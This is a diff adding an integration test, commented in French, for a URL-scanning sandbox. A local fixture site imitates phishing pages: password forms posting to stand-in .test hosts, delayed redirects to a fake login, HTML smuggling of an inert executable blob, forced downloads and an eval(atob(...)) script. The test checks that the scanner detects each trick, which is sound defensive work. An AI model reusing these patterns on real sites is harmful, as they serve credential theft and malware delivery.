@@ -1,0 +1,197 @@
+# SPDX-FileCopyrightText: 2026 GuatX
+# SPDX-License-Identifier: AGPL-3.0-or-later
+"""Ce que la capture VOIT d'une page qui se comporte mal, contre l'image runner
+réelle : redirection tardive, téléchargements, HTML smuggling, iframe, popup,
+shadow DOM, script externe, appels réseau différés.
+
+Chaque page de la fixture reproduit un comportement qui sortait « benign », sans
+trace, avant `runner_recon/observe.py`. Même pattern que les autres tests
+d'intégration : docker requis (skip sinon), réseau privé dédié, nettoyage en
+`finally`. Le garde egress est coupé ici (cible privée) ; il a ses propres tests
+(tests/test_egress_integration.py)."""
+from __future__ import annotations
+
+import hashlib
+import json
+import shutil
+import subprocess
+import time
+import uuid
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
+
+import pytest
+
+pytestmark = pytest.mark.integration
+
+_ROOT = Path(__file__).resolve().parent.parent
+_IMAGE = "ocular-runner-recon:latest"
+_PAYLOAD = b"MZ" + b"A" * 5000          # signature PE, contenu inerte
+
+_SITE = r'''
+import http.server
+PAYLOAD = b"MZ" + b"A" * 5000
+FORM = b'<form action="http://%s.test/p" method="post"><input type="password" name="p"></form>'
+PAGES = {
+    "/hop": b"""<!doctype html><title>Leurre</title><script src="/ext.js"></script>
+<iframe src="/cadre"></iframe><div id="h"></div><script>
+document.getElementById("h").attachShadow({mode: "open"}).innerHTML =
+  "<form action=" + "'http://ombre" + ".test/p' method='post'><input type='password'></form>";
+const lien = (href, nom) => { const a = document.createElement("a");
+  a.href = href; a.download = nom; document.body.append(a); a.click(); };
+lien("/dl/facture.zip", "facture.zip");
+lien(URL.createObjectURL(new Blob([new Uint8Array([77, 90, 1, 2, 3])])), "contrebande.exe");
+window.open("/popup");
+</script>""",
+    "/cadre": b"<!doctype html><p>Votre compte est suspendu</p>" + FORM % b"cadre",
+    "/popup": b"<!doctype html><title>popup</title>" + FORM % b"popup",
+    "/ext.js": b'eval(atob("dmFyIGE9MQ=="));',
+    "/tardive": b"""<!doctype html><title>Patientez</title>
+<script>setTimeout(() => { location.href = "/connexion"; }, 6000)</script>""",
+    "/refresh": b"""<!doctype html><title>Patientez</title>
+<meta http-equiv="refresh" content="11;url=/connexion">""",
+    "/connexion": b"<!doctype html><title>Connexion</title>" + FORM % b"tardif",
+    "/minuteur": b"""<!doctype html><title>Minuteur</title>
+<script>for (const t of [500, 2500, 5000]) setTimeout(() => fetch("/t" + t), t)</script>""",
+    "/calme": b"<!doctype html><title>Calme</title><p>rien</p>",
+}
+
+class H(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        path = self.path.split("?")[0]
+        if path == "/depart":
+            self.send_response(302)
+            self.send_header("Location", "/hop")
+            self.end_headers()
+            return
+        self.send_response(200)
+        if path.startswith("/dl/"):
+            self.send_header("Content-Type", "application/octet-stream")
+            self.send_header("Content-Disposition", "attachment; filename=" + path[4:])
+            body = PAYLOAD
+        else:
+            body = PAGES.get(path, b"ok")
+            self.send_header("Content-Type", "text/javascript" if path.endswith(".js") else "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def log_message(self, *a):
+        pass
+
+http.server.ThreadingHTTPServer(("0.0.0.0", 9000), H).serve_forever()
+'''
+
+_PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe")
+
+
+@pytest.fixture(scope="module")
+def captures() -> dict[str, dict]:
+    """Une capture par page, deux à la fois (un navigateur ≈ 1 Gio)."""
+    docker = shutil.which("docker")
+    if docker is None:
+        pytest.skip("docker CLI absent de l'hôte")
+    subprocess.run([docker, "build", "-f", "runner_recon/Dockerfile", "-t", _IMAGE, "."],
+                   cwd=_ROOT, check=True, capture_output=True, timeout=900)
+    suffix = uuid.uuid4().hex[:8]
+    net, site = f"ocular-exhaustive-net-{suffix}", f"ocular-exhaustive-site-{suffix}"
+    subprocess.run([docker, "network", "create", net], check=True, capture_output=True)
+    try:
+        subprocess.run([docker, "run", "-d", "--rm", "--name", site, "--network", net,
+                        "python:3.11-slim", "python3", "-c", _SITE], check=True, capture_output=True)
+        probe = "import urllib.request; urllib.request.urlopen('http://localhost:9000/calme', timeout=1)"
+        for _ in range(30):
+            if subprocess.run([docker, "exec", site, "python3", "-c", probe],
+                              capture_output=True).returncode == 0:
+                break
+            time.sleep(0.5)
+
+        def capture(path: str) -> dict:
+            from broker.launcher import RECON_SECCOMP, base_hardening
+            proc = subprocess.run(
+                [docker, "run", *base_hardening(f"ocular-exhaustive-{uuid.uuid4().hex[:8]}"),
+                 "--network", net, "--security-opt", f"seccomp={RECON_SECCOMP}",
+                 "--tmpfs", "/work:size=512m,mode=1777", "--tmpfs", "/tmp:size=64m,mode=1777",
+                 "--memory", "4g", "--pids-limit", "512", "-e", "OCULAR_EGRESS_GUARD=0",
+                 _IMAGE, "--url", f"http://{site}:9000{path}"],
+                cwd=_ROOT, capture_output=True, timeout=120)
+            assert proc.stdout, proc.stderr.decode()[-2000:]
+            return json.loads(proc.stdout)["result"]
+
+        with ThreadPoolExecutor(max_workers=2) as pool:
+            yield dict(zip(_PATHS, pool.map(capture, _PATHS)))
+    finally:
+        subprocess.run([docker, "rm", "-f", site], capture_output=True)
+        subprocess.run([docker, "network", "rm", net], capture_output=True)
+
+
+def _path(url: str) -> str:
+    return "/" + url.split(":9000/", 1)[-1]
+
+
+def _signals(result: dict) -> set[str]:
+    return {s["key"] for s in result["triage"]["signals"]}
+
+
+@pytest.mark.parametrize("page", ["/tardive", "/refresh"])
+def test_late_redirect_is_followed(captures, page):
+    r = captures[page]
+    assert _path(r["dom"]["final_url"]) == "/connexion"
+    assert [_path(u) for u in r["dom"]["redirect_chain"]] == [page, "/connexion"]
+    assert "http://tardif.test/p" in [f["action"] for f in r["dom"]["forms"]]
+    assert "final" in [s["phase"] for s in r["screenshots"]]   # le faux login est MONTRÉ
+
+
+def test_delayed_requests_are_seen(captures):
+    seen = {_path(n["url"]) for n in captures["/minuteur"]["network"]}
+    assert {"/t500", "/t2500", "/t5000"} <= seen
+
+
+def test_page_downloads_are_identified_never_stored(captures):
+    r = captures["/depart"]
+    by_name = {d["filename"]: d for d in r["downloads"]}
+    archive, smuggled = by_name["facture.zip"], by_name["contrebande.exe"]
+    assert archive["sha256"] == "sha256:" + hashlib.sha256(_PAYLOAD).hexdigest()
+    assert archive["size"] == len(_PAYLOAD)
+    assert archive["kind"] == "pe" and archive["executable"]   # un .zip qui n'en est pas un
+    assert smuggled["smuggled"] and smuggled["executable"] and smuggled["size"] == 5
+    assert all(d["trigger"] == "page" and d["error"] is None for d in r["downloads"])
+    # `malicious` vient de l'iframe (mot de passe + urgence + envoi externe).
+    assert r["verdict"] == "malicious"
+    assert {"html_smuggling", "executable_download", "auto_download"} <= _signals(r)
+
+
+def test_download_is_not_a_redirect(captures):
+    chain = [_path(u) for u in captures["/depart"]["dom"]["redirect_chain"]]
+    assert chain == ["/depart", "/hop"]
+
+
+def test_forms_outside_the_main_document_are_found(captures):
+    forms = {f["action"]: f for f in captures["/depart"]["dom"]["forms"]}
+    assert _path(forms["http://cadre.test/p"]["source"]) == "/cadre"
+    assert _path(forms["http://popup.test/p"]["source"]) == "/popup"
+    assert forms["http://ombre.test/p"]["source"] == "shadow-dom"
+    assert all(f["method"] == "POST" for f in forms.values())
+    assert [_path(u) for u in captures["/depart"]["dom"]["popups"]] == ["/popup"]
+
+
+def test_external_script_content_is_read(captures):
+    script = next(s for s in captures["/depart"]["scripts"] if s["url"].endswith("/ext.js"))
+    assert script["sha256"] and script["size"] == len('eval(atob("dmFyIGE9MQ=="));')
+    assert {"Dynamic code evaluation", "Base64 decode"} <= set(script["rules"])
+
+
+def test_submitted_url_that_is_a_file(captures):
+    r = captures["/dl/mise-a-jour.exe"]
+    (d,) = r["downloads"]
+    assert d["trigger"] == "navigation" and d["executable"] and d["size"] == len(_PAYLOAD)
+    assert r["dom"]["redirect_chain"] == []
+    assert not [c for c in r["console"] if c["level"] == "error"]   # ce n'est pas un échec
+    assert r["triage"]["band"] == "medium" and r["verdict"] == "unknown"   # aucune page à juger
+
+
+def test_quiet_page_stays_benign(captures):
+    r = captures["/calme"]
+    assert r["verdict"] == "benign" and r["triage"]["score"] == 5
+    assert r["downloads"] == [] and r["dom"]["popups"] == [] and r["scripts"] == []
+    assert len(r["screenshots"]) == 1
